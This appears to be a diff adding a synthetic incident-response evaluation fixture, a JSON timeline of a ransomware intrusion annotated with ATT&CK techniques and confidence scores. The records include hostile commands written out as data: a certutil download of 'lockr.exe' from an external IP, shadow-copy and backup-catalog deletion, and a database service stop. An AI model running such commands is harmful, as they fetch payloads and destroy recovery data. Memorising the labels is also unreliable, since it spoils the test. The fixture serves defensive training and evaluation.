@@ -1,0 +1,322 @@
+[
+  {
+    "artifact_id": "evt_00001",
+    "timestamp": "2021-03-14T02:10:11Z",
+    "event_type": "ConnectionAllowed",
+    "actor": "PERIMETER-FW",
+    "object": "198.51.100.23->10.2.0.20:3389",
+    "command": "",
+    "src_ip": "198.51.100.23",
+    "dst_ip": "10.2.0.20",
+    "raw": {
+      "host": "PERIMETER-FW",
+      "dst_port": "3389",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1133",
+    "technique_name": "External Remote Services",
+    "reason": "Firewall allowed an inbound RDP (3389) connection from an external IP to the file server.",
+    "confidence": 0.6
+  },
+  {
+    "artifact_id": "evt_00002",
+    "timestamp": "2021-03-14T02:10:40Z",
+    "event_type": "LogonFailure",
+    "actor": "administrator",
+    "object": "",
+    "command": "",
+    "src_ip": "198.51.100.23",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1110.001",
+    "technique_name": "Brute Force: Password Guessing",
+    "reason": "Failed logon for administrator from the external IP; first of several rapid attempts.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00003",
+    "timestamp": "2021-03-14T02:10:44Z",
+    "event_type": "LogonFailure",
+    "actor": "administrator",
+    "object": "",
+    "command": "",
+    "src_ip": "198.51.100.23",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1110.001",
+    "technique_name": "Brute Force: Password Guessing",
+    "reason": "Second failed logon for administrator from the same external IP within seconds.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00004",
+    "timestamp": "2021-03-14T02:10:49Z",
+    "event_type": "LogonFailure",
+    "actor": "svc_backup",
+    "object": "",
+    "command": "",
+    "src_ip": "198.51.100.23",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1110.001",
+    "technique_name": "Brute Force: Password Guessing",
+    "reason": "Failed logon for a different account (svc_backup) from the same external IP; guessing across accounts.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00005",
+    "timestamp": "2021-03-14T02:11:03Z",
+    "event_type": "LogonSuccess",
+    "actor": "svc_backup",
+    "object": "RDP (logon type 10)",
+    "command": "",
+    "src_ip": "198.51.100.23",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1078",
+    "technique_name": "Valid Accounts",
+    "reason": "Successful remote interactive logon as svc_backup from the same external IP right after the failed attempts.",
+    "confidence": 0.6
+  },
+  {
+    "artifact_id": "evt_00006",
+    "timestamp": "2021-03-14T02:12:30Z",
+    "event_type": "ProcessCreate",
+    "actor": "cmd.exe",
+    "object": "",
+    "command": "cmd.exe /c whoami /all",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1033",
+    "technique_name": "System Owner/User Discovery",
+    "reason": "whoami /all enumerates the current user, groups and privileges.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00007",
+    "timestamp": "2021-03-14T02:12:51Z",
+    "event_type": "ProcessCreate",
+    "actor": "cmd.exe",
+    "object": "",
+    "command": "cmd.exe /c tasklist /svc",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1057",
+    "technique_name": "Process Discovery",
+    "reason": "tasklist /svc lists running processes and the services hosted in them.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00008",
+    "timestamp": "2021-03-14T02:13:20Z",
+    "event_type": "ProcessCreate",
+    "actor": "cmd.exe",
+    "object": "",
+    "command": "cmd.exe /c net share",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1135",
+    "technique_name": "Network Share Discovery",
+    "reason": "net share lists the shared folders on the file server.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00009",
+    "timestamp": "2021-03-14T02:14:25Z",
+    "event_type": "ProcessCreate",
+    "actor": "certutil.exe",
+    "object": "198.51.100.23:80",
+    "command": "certutil.exe -urlcache -split -f http://198.51.100.23/lockr.exe C:\\Windows\\Temp\\lockr.exe",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "198.51.100.23",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "80",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1105",
+    "technique_name": "Ingress Tool Transfer",
+    "reason": "certutil downloads an executable from the external IP into C:\\Windows\\Temp.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00010",
+    "timestamp": "2021-03-14T02:14:50Z",
+    "event_type": "ProcessCreate",
+    "actor": "net.exe",
+    "object": "MSSQLSERVER",
+    "command": "net stop MSSQLSERVER /y",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1489",
+    "technique_name": "Service Stop",
+    "reason": "Database service stopped immediately before the destructive steps.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00011",
+    "timestamp": "2021-03-14T02:15:02Z",
+    "event_type": "ProcessCreate",
+    "actor": "vssadmin.exe",
+    "object": "",
+    "command": "vssadmin.exe delete shadows /all /quiet",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1490",
+    "technique_name": "Inhibit System Recovery",
+    "reason": "All volume shadow copies deleted, removing local restore points.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00012",
+    "timestamp": "2021-03-14T02:15:10Z",
+    "event_type": "ProcessCreate",
+    "actor": "wbadmin.exe",
+    "object": "",
+    "command": "wbadmin.exe delete catalog -quiet",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1490",
+    "technique_name": "Inhibit System Recovery",
+    "reason": "Windows Backup catalog deleted, removing backup restore information.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00013",
+    "timestamp": "2021-03-14T02:15:30Z",
+    "event_type": "ProcessCreate",
+    "actor": "lockr.exe",
+    "object": "",
+    "command": "C:\\Windows\\Temp\\lockr.exe --encrypt D:\\Shares",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1486",
+    "technique_name": "Data Encrypted for Impact",
+    "reason": "The downloaded executable was run against the D:\\Shares directory with an encrypt argument.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00014",
+    "timestamp": "2021-03-14T02:16:05Z",
+    "event_type": "FileCreate",
+    "actor": "lockr.exe",
+    "object": "D:\\Shares\\Finance\\Q4_budget.xlsx.locked",
+    "command": "",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1486",
+    "technique_name": "Data Encrypted for Impact",
+    "reason": "Encrypted copy with a .locked extension written in the finance share.",
+    "confidence": 0.95
+  },
+  {
+    "artifact_id": "evt_00015",
+    "timestamp": "2021-03-14T02:16:06Z",
+    "event_type": "FileCreate",
+    "actor": "lockr.exe",
+    "object": "D:\\Shares\\README_RESTORE.txt",
+    "command": "",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1486",
+    "technique_name": "Data Encrypted for Impact",
+    "reason": "Ransom-note style file written into the encrypted share.",
+    "confidence": 0.8
+  },
+  {
+    "artifact_id": "evt_00016",
+    "timestamp": "2021-03-14T02:16:50Z",
+    "event_type": "FileDelete",
+    "actor": "cmd.exe",
+    "object": "C:\\Windows\\Temp\\lockr.exe",
+    "command": "",
+    "src_ip": "10.2.0.20",
+    "dst_ip": "",
+    "raw": {
+      "host": "SRV-FILE01",
+      "dst_port": "",
+      "source": "incident_03 (synthetic, constructed for Phase 2 evaluation)"
+    },
+    "suspicious": true,
+    "technique_id": "T1070.004",
+    "technique_name": "Indicator Removal: File Deletion",
+    "reason": "The ransomware executable was deleted from disk after it finished.",
+    "confidence": 0.8
+  }
+]
